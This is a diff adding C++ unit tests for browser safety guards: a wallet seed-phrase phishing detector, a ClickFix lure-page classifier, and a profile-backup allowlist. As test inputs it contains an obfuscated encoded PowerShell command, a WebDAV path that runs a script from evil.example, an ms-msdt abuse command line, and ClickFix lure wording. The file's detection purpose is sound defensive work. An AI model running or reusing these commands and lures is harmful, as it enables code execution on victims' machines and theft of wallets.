@@ -16,7 +16,9 @@
 #include "components/boring/downloads/binary_inspector.h"
 #include "components/boring/downloads/download_hygiene.h"
 #include "components/boring/folder_copy/profile_backup.h"
+#include "components/boring/guards/clickfix_page_guard.h"
 #include "components/boring/guards/qr_inspector.h"
+#include "components/boring/guards/shell_command.h"
 #include "components/boring/i18n/i18n.h"
 #include "components/boring/importer/bookmarks_html_importer.h"
 #include "components/boring/media/media_diagnostics.h"
@@ -33,6 +35,7 @@
 #include "components/boring/scam/bitb_oauth_guard.h"
 #include "components/boring/scam/family_safe_mode.h"
 #include "components/boring/scam/safety_log.h"
+#include "components/boring/scam/wallet_seed_guard.h"
 #include "components/boring/screenshot/pii_redactor.h"
 #include "components/boring/search/search_bangs.h"
 #include "components/boring/session_guard/named_sessions_store.h"
@@ -1165,6 +1168,84 @@ TEST(BoringArticleArchiverTest, SanitizeMarkdownAndOfflineHtmlCsp) {
   EXPECT_NE(html.content.find(br::kOfflineHtmlCspContent), std::string::npos);
   EXPECT_EQ(html.content.find("<script"), std::string::npos);
   EXPECT_NE(br::SanitizeArchiveFilename("CON.txt", ".md"), "CON.md");
+}
+
+TEST(BoringWalletSeedGuardTest, DetectsSeedGridAndExemptsOfficialHosts) {
+  EXPECT_EQ(SanitizeWalletHost(
+                "https://user:pw@MetaMask-Verify.Example.Invalid:8443/path?a=1"),
+            "metamask-verify.example.invalid");
+  EXPECT_TRUE(IsOfficialOrExemptWalletHost("docs.metamask.io"));
+  EXPECT_FALSE(IsOfficialOrExemptWalletHost("metamask-verify.example.invalid"));
+
+  WalletSeedSignal sig;
+  sig.page_host = "metamask-verify.example.invalid";
+  sig.page_registrable_domain = "example.invalid";
+  sig.seed_word_input_count = 12;
+  sig.total_grid_text_inputs = 12;
+  sig.has_word_count_selector = true;
+  sig.title = "MetaMask Restore Wallet";
+  sig.primary_heading = "Enter 12-word Secret Recovery Phrase";
+  sig.cta_text = "Confirm Secret Recovery Phrase";
+
+  const WalletSeedVerdict verdict = AnalyzeWalletSeedSignal(sig);
+  EXPECT_TRUE(verdict.is_phishing);
+  EXPECT_EQ(verdict.kind, WalletThreatKind::kSeedPhraseGrid);
+  EXPECT_TRUE(HasWalletRiskFlag(verdict, WalletRiskFlag::kSeedWordInputGrid));
+  EXPECT_EQ(verdict.impersonated_wallet, "MetaMask");
+
+  sig.page_host = "docs.metamask.io";
+  sig.page_registrable_domain = "metamask.io";
+  const WalletSeedVerdict official = AnalyzeWalletSeedSignal(sig);
+  EXPECT_FALSE(official.is_phishing);
+  EXPECT_EQ(official.kind, WalletThreatKind::kNone);
+}
+
+TEST(BoringClickFixV2Test, PageStepGuardAndShellCommandDeobfuscation) {
+  namespace bg = boring::guards;
+
+  const bg::ClickFixPageResult run_res = bg::ClassifyClickFixPage(
+      "Verify you are human: 1. Press Win+R 2. Press Ctrl+V 3. Press Enter",
+      "Human Verification");
+  EXPECT_TRUE(run_res.is_clickfix);
+  EXPECT_EQ(run_res.kind, bg::ClickFixPageKind::kClickFixRunDialog);
+
+  const bg::ClickFixPageResult filefix_res = bg::ClassifyClickFixPage(
+      "Document Check: Open File Explorer address bar (Ctrl+L), press Ctrl+V, "
+      "and press Enter to verify.",
+      "Human Verification");
+  EXPECT_TRUE(filefix_res.is_clickfix);
+  EXPECT_EQ(filefix_res.kind, bg::ClickFixPageKind::kFileFixExplorerBar);
+
+  const bg::ClickFixPageResult benign_res = bg::ClassifyClickFixPage(
+      "Keyboard shortcuts in Windows: Win+R opens Run, Ctrl+C copies, "
+      "Ctrl+V pastes, Ctrl+Z undoes, Alt+Tab switches windows.",
+      "Windows Keyboard Shortcuts Reference");
+  EXPECT_FALSE(benign_res.is_clickfix);
+
+  const std::string obf = "p\xE2\x80\x8B''owershell -enc SQBFAFgA";
+  const std::string clean = bg::DeobfuscateShellCommand(obf);
+  EXPECT_EQ(clean.find("\xE2\x80\x8B"), std::string::npos);
+  EXPECT_TRUE(bg::LooksLikeShellCommand(obf));
+  EXPECT_TRUE(
+      bg::LooksLikeShellCommand("\\\\evil.example@SSL\\DavWWWRoot\\verify.cmd"));
+  EXPECT_TRUE(bg::LooksLikeShellCommand(
+      "ms-msdt:/id PCWDiagnostic /skip force /param \"IT_RebrowseForFile=x\""));
+  EXPECT_FALSE(bg::LooksLikeShellCommand("git status && pytest -n auto"));
+}
+
+TEST(BoringProfileBackupWave24Test, TenStoreAllowlistAndLegacyReaderAlias) {
+  namespace fc = boring::folder_copy;
+
+  EXPECT_TRUE(fc::IsAllowedBackupLocalFilename("Boring Notes"));
+  EXPECT_TRUE(fc::IsAllowedBackupLocalFilename("Boring Search Bangs"));
+  EXPECT_TRUE(fc::IsAllowedBackupLocalFilename("boring_named_sessions.json"));
+  EXPECT_TRUE(fc::IsAllowedBackupLocalFilename("Boring Reader Prefs"));
+  EXPECT_TRUE(fc::IsAllowedBackupLocalFilename("boring_reader_prefs.json"));
+  EXPECT_FALSE(fc::IsAllowedBackupLocalFilename("../Boring Notes"));
+  EXPECT_FALSE(fc::IsAllowedBackupLocalFilename("Cookies"));
+  EXPECT_EQ(fc::ResolveBackupRestoreFilename("boring_reader_prefs.json"),
+            "Boring Reader Prefs");
+  EXPECT_EQ(fc::ResolveBackupRestoreFilename("Boring Notes"), "Boring Notes");
 }
 
 }  // namespace
